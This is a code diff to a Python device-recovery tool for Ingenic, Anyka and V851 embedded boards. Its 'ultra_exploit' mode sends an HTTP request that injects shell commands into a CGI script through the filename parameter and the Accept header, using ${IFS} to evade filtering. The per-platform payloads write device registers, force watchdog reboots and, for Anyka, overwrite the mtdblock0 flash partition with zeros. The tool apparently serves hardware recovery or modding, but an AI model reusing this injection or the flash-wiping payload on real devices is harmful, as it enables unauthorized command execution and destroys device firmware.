@@ -16,10 +16,12 @@ import time
 import uploader
 import usb.core
 
-#USB_VID = 0xA108
-#USB_PID = 0xEAEF
-USB_VID = 0x1F3A
-USB_PID = 0xEFE8
+PLATFORM_USB_IDS = {
+    "ingenic": (0xA108, 0xEAEF),
+    "anyka": (0x2C91, 0x0A00),
+    "v821": (0x1F3A, 0xEFE8),
+    "v851": (0x1F3A, 0xEFE8),
+}
 
 USB_VENDOR_REQ_VID = 0x05AC
 USB_VENDOR_REQ_PID = 0x12A8
@@ -27,6 +29,19 @@ USB_VENDOR_REQ_TYPE = 0x40
 USB_VENDOR_REQ_CODE = 0x88
 USB_VENDOR_REQ_WVALUE = 0x0001
 USB_VENDOR_REQ_WINDEX = 0x0000
+
+ACCEPT_PAYLOADS = {
+    "ingenic": (
+        "devmem${IFS}0x100000cc${IFS}32${IFS}0x42575302;"
+        "echo${IFS}wdt${IFS}>/proc/jz/reset/reset;env"
+    ),
+    "anyka": "dd${IFS}if=/dev/zero${IFS}of=/dev/mtdblock0;sync;reboot;",
+    "v851": (
+        "echo${IFS}0x07090108${IFS}0x5aa5a55a>/sys/class/sunxi_dump/write;"
+        "cat${IFS}/sys/class/sunxi_dump/write;reboot;"
+    ),
+}
+
 
 def _parse_usb_id(value: str) -> int:
     try:
@@ -44,6 +59,12 @@ def parse_args() -> argparse.Namespace:
         help="How to trigger reboot to recovery",
     )
     p.add_argument(
+        "--platform",
+        choices=PLATFORM_USB_IDS,
+        default="ingenic",
+        help="Platform selecting the reboot payload and expected USB ID (default: ingenic)",
+    )
+    p.add_argument(
         "--early-host",
         help="Early-stage IP/hostname used for reboot-to-recovery",
     )
@@ -51,25 +72,23 @@ def parse_args() -> argparse.Namespace:
         "--verify",
         action=argparse.BooleanOptionalAction,
         default=True,
-        help=f"Wait for USB device {USB_VID:04x}:{USB_PID:04x} after reboot",
+        help="Wait for the platform USB recovery device after reboot",
     )
     p.add_argument(
         "--verify-timeout",
         type=float,
-        default=5.0,
+        default=20.0,
         help="Timeout in seconds for USB verification",
     )
     p.add_argument(
         "--vid",
         type=_parse_usb_id,
-        default=USB_VID,
-        help=f"USB vendor id to verify (default: 0x{USB_VID:04x})",
+        help="Override the platform USB vendor id to verify",
     )
     p.add_argument(
         "--pid",
         type=_parse_usb_id,
-        default=USB_PID,
-        help=f"USB product id to verify (default: 0x{USB_PID:04x})",
+        help="Override the platform USB product id to verify",
     )
     p.add_argument(
         "--vendor-vid",
@@ -111,15 +130,12 @@ def _is_http_root_alive(host: str, timeout: float = 1.0) -> bool:
         return False
 
 
-def _run_ultra_exploit(early_host: str) -> int:
+def _run_ultra_exploit(early_host: str, platform: str) -> int:
     if not _is_http_root_alive(early_host, timeout=1.0):
         print(f"[!] ultra_exploit skipped: {early_host} does not answer on / (1s timeout)")
         return 1
 
-    accept_payload = (
-        "devmem${IFS}0x100000cc${IFS}32${IFS}0x42575302;"
-        "echo${IFS}wdt${IFS}>/proc/jz/reset/reset;env"
-    )
+    accept_payload = ACCEPT_PAYLOADS[platform]
     request = (
         "POST /cgi-bin/submition.cgi?filename=a;sh$IFS-c$IFS$HTTP_ACCEPT;& HTTP/1.1\r\n"
         f"Host: {early_host}\r\n"
@@ -195,23 +211,34 @@ def run_reboot_to_recovery(
     mode: str,
     early_host: str | None,
     verify: bool = True,
-    verify_timeout: float = 5.0,
-    vid: int = USB_VID,
-    pid: int = USB_PID,
+    verify_timeout: float = 20.0,
+    vid: int | None = None,
+    pid: int | None = None,
     vendor_vid: int = USB_VENDOR_REQ_VID,
     vendor_pid: int = USB_VENDOR_REQ_PID,
     vendor_timeout: int = 1000,
+    platform: str = "ingenic",
 ) -> int:
     if mode == "none":
         print("[*] Reboot-to-recovery mode: none (skipping)")
         return 0
+
+    if platform not in PLATFORM_USB_IDS:
+        print(f"[!] Unknown reboot platform: {platform}")
+        return 2
+    platform_vid, platform_pid = PLATFORM_USB_IDS[platform]
+    vid = platform_vid if vid is None else vid
+    pid = platform_pid if pid is None else pid
 
     if mode != "vendor_request" and not early_host:
         print(f"[!] --early-host is required for reboot mode '{mode}'")
         return 2
 
     if mode == "ultra_exploit":
-        rc = _run_ultra_exploit(early_host)
+        if platform not in ACCEPT_PAYLOADS:
+            print(f"[!] ultra_exploit is not supported on platform '{platform}'")
+            return 2
+        rc = _run_ultra_exploit(early_host, platform)
     elif mode == "modern":
         rc = _run_step([
             "--host", early_host,
@@ -246,6 +273,7 @@ def main() -> int:
         vendor_vid=args.vendor_vid,
         vendor_pid=args.vendor_pid,
         vendor_timeout=args.vendor_timeout,
+        platform=args.platform,
     )
 
 
